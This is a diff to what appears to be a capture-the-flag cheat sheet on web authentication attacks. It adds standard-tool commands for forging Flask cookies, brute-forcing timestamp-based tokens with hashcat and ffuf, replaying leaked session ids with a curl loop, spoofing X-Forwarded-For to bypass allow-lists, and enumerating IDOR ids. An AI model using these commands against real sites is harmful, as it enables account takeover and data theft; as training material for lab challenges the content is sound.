@@ -16,13 +16,14 @@ Also look at: URL params, hidden form fields, `Authorization:` header, localStor
 | `eyJ…`.`eyJ…`.`sig` (3 parts) | **JWT** | §1a |
 | Flask `session=eyJ…`.`XXXX`.`sig` / `.eJw…` | signed Flask cookie | `flask-unsign --decode -c '<cookie>'` → flag inside? Else crack `--unsign --wordlist wordlists/secrets/flask-secret-keys.txt` → `--sign` with `role: admin` ([flask-unsign](../tools/flask-unsign.md)) |
 | Express `s%3A…` | signed connect.sid | need the secret (from a leak) → [client-side-trust](../03-auth/client-side-trust.md#signed-framework-cookies) |
-| 32/40/64 hex, changes per login | maybe `md5(user)` / `sha1(user:time)` | `python scripts/auth/token_recipe.py <tok> --user <you> --ts-window 60` → recipe found → compute admin's. Recipe has a timestamp → trigger the admin login yourself ("refresh on-call", "rotate") and try every second around it: `ts_token_brute.py $T --trigger /bot/refresh-oncall --check /ticket/admin --cookie-name token --fmt 'sha1:admin:{ts}'` (auth9) → [predictable-tokens](../03-auth/predictable-tokens.md) |
+| 32/40/64 hex, changes per login | maybe `md5(user)` / `sha1(user:time)` | `python scripts/auth/token_recipe.py <tok> --user <you> --ts-window 60` → recipe found → compute admin's. Recipe has a timestamp → trigger the admin login yourself ("refresh on-call", "rotate") and try every second around it: `ts_token_brute.py $T --trigger /bot/refresh-oncall --check /ticket/admin --cookie-name token --fmt 'sha1:admin:{ts}'` (auth9). Standard tools: `hashcat -m 100 -a 3 tok.txt '<you>:?d?d?d?d?d?d?d?d?d?d'` finds the recipe; `sha1sum` in a `seq` loop + `ffuf -b 'token=FUZZ'` tries the seconds → [predictable-tokens](../03-auth/predictable-tokens.md) |
 | `gASV…`, `rO0AB…`, `O:4:"User"` | serialized object | [deserialization](deserialization.md) |
 | random, long | real session | §2 (steal one) or §3–§5 |
 
 ### 1a. JWT (in this order)
 ```bash
 python scripts/auth/jwt_tool_lite.py decode <jwt>
+python jwt_tool.py <jwt>                          # standard tool (or jwt.io / CyberChef "JWT Decode")
 ```
 | Step | You see | Go |
 |---|---|---|
@@ -35,7 +36,7 @@ python scripts/auth/jwt_tool_lite.py decode <jwt>
 | Where | Do |
 |---|---|
 | a public page has URLs with `sid=`/`token=` | open it → you are that user (auth3) → [token-in-url](../03-auth/token-in-url.md) |
-| `/diagnostics`, `/debug`, logs list session ids | replay each: `python scripts/auth/session_swap.py $T --source /diagnostics --regex '[0-9a-f]{32}' --cookie sid --check /dashboard` (auth14) |
+| `/diagnostics`, `/debug`, logs list session ids | replay each: `python scripts/auth/session_swap.py $T --source /diagnostics --regex '[0-9a-f]{32}' --cookie sid --check /dashboard` (auth14). curl only: `for s in $(curl -s $T/diagnostics \| grep -oE '[0-9a-f]{32}'); do curl -s -b "sid=$s" $T/dashboard \| grep -o 'flag{[^}]*}'; done` |
 | logout, then reuse the old cookie → still in | sessions never expire → any leaked old sid works → [session-hijack](../03-auth/session-hijack.md) |
 | a bot/admin reads something you write | steal its cookie → [xss](xss.md) |
 
@@ -45,14 +46,14 @@ python scripts/auth/jwt_tool_lite.py decode <jwt>
 | `-H "Referer: $T/<the page it names>"` | auth2 → [trusted-headers](../03-auth/trusted-headers.md) |
 | `-H 'X-Forwarded-For: 127.0.0.1'` (also `X-Real-IP`, `Forwarded: for=127.0.0.1`) | IP allow-list bypass |
 | `-H 'User-Agent: <the one it wants>'` | UA gate |
-| `python scripts/recon/bypass_403.py $T/admin -c 'session=…'` | path/method mismatch → [forced-browsing](../04-access-control/forced-browsing.md) |
+| `python scripts/recon/bypass_403.py $T/admin -c 'session=…'`, or `ffuf -u $T/admin -X FUZZ -w wordlists/fuzz/http-methods.txt -mc all -b 'session=…'` | path/method mismatch → [forced-browsing](../04-access-control/forced-browsing.md) |
 | just request `/admin`, `/manager`, `/api/admin/*` from the JS with your cookie | link hidden, page not protected |
 
 ## 4. Objects by id (IDOR)
 Your object is `/note/5`, `?id=5`, `/api/users/5`, `{"id":5}`.
 | Try | You see | Go |
 |---|---|---|
-| ids `1`, `0`, `4`, `6` | someone else's object | enumerate: `python scripts/leak/idor_enum.py "$T/note/{}" --range 0-100 -c 'session=…'` (notes1) |
+| ids `1`, `0`, `4`, `6` | someone else's object | enumerate: `python scripts/leak/idor_enum.py "$T/note/{}" --range 0-100 -c 'session=…'`, or `seq 0 100 > ids.txt; ffuf -u $T/note/FUZZ -w ids.txt -b 'session=…' -mc 200` (notes1) |
 | same, plus `?verbose=true`, `?debug=1`, `?fields=*`, `.json` | extra fields (password, flag, notice) | leak5 → [idor](../04-access-control/idor.md) |
 | other ids | 403 / 404 | try the **API** route, another verb (`PUT`/`DELETE`), id in body vs URL, `id[]=1`, UUIDs from other pages |
 | `id=2-1` | same as `id=1` | it's also SQL → [sqli](sqli.md) |
